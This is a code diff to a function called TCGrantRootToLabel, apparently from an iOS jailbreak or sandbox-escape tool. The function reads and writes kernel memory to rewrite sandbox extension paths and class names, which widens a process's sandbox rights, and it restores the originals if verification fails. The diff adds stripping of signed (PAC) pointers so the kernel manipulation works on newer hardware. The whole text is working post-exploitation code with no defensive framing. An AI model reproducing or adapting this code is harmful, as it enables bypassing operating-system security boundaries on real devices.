@@ -233,21 +233,23 @@ static BOOL TCGrantRootToLabel(uint64_t label, NSError **error) {
             if (!TCIsKernelPointer(classNodePtr)) continue;
             TCExtensionClassNode node = {0};
             if (!TCReadBuffer(classNodePtr, &node, sizeof(node))) continue;
-            if (!TCIsKernelPointer(node.class_name)) continue;
+            uint64_t classNamePtr = TCStripSignedPointer(node.class_name);
+            if (!TCIsKernelPointer(classNamePtr)) continue;
             char className[128] = {0};
-            if (!TCReadBuffer(node.class_name, className, sizeof(className) - 1)) continue;
+            if (!TCReadBuffer(classNamePtr, className, sizeof(className) - 1)) continue;
             BOOL isContainer = strstr(className, "com.apple.sandbox.container") != NULL;
             if (pass == 0 && !isContainer) continue;
             if (pass == 1 && isContainer) continue;
-            if (!TCIsKernelPointer(node.ext_list_head)) continue;
-            uint64_t extPtr = node.ext_list_head;
+            uint64_t extPtr = TCStripSignedPointer(node.ext_list_head);
+            if (!TCIsKernelPointer(extPtr)) continue;
             TCExtension ext = {0};
             if (!TCReadBuffer(extPtr, &ext, sizeof(ext))) continue;
-            if (!TCIsKernelPointer(ext.data_ptr)) continue;
+            uint64_t extDataPtr = TCStripSignedPointer(ext.data_ptr);
+            if (!TCIsKernelPointer(extDataPtr)) continue;
             if (ext.path_len == 0 || ext.path_len > 0x10000) continue;
 
             uint8_t originalPath[48] = {0};
-            if (!TCReadBuffer(ext.data_ptr, originalPath, sizeof(originalPath))) continue;
+            if (!TCReadBuffer(extDataPtr, originalPath, sizeof(originalPath))) continue;
             TCExtensionClassNode originalNode = node;
             uint8_t originalExtensionTail[16] = {0};
             if (!TCReadBuffer(extPtr + 0x50, originalExtensionTail,
@@ -260,11 +262,11 @@ static BOOL TCGrantRootToLabel(uint64_t label, NSError **error) {
             size_t classLen = strlen(newClass);
             memcpy(pathAndClass + 2, newClass, classLen + 1);
             size_t writeLen = 2 + classLen + 1;
-            BOOL ok = TCWriteBufferChecked(ext.data_ptr, pathAndClass, writeLen);
+            BOOL ok = TCWriteBufferChecked(extDataPtr, pathAndClass, writeLen);
             if (ok) {
                 // Update the class_name pointer while preserving the rest of
                 // the zone node.
-                uint64_t newClassPtr = ext.data_ptr + 2;
+                uint64_t newClassPtr = extDataPtr + 2;
                 uint8_t nodeBytes[0x20] = {0};
                 memcpy(nodeBytes, &node, sizeof(node));
                 memcpy(nodeBytes + 0x10, &newClassPtr, sizeof(newClassPtr));
@@ -293,7 +295,7 @@ static BOOL TCGrantRootToLabel(uint64_t label, NSError **error) {
                                      sizeof(originalExtensionTail));
                 TCWrite64Checked(extPtr + 0x48, ext.path_len);
                 TCWriteBufferChecked(classNodePtr, &originalNode, sizeof(originalNode));
-                TCWriteBufferChecked(ext.data_ptr, originalPath, sizeof(originalPath));
+                TCWriteBufferChecked(extDataPtr, originalPath, sizeof(originalPath));
                 if (error) *error = TCSandboxError(4,
                     @"sandbox extension write verification failed");
                 return NO;
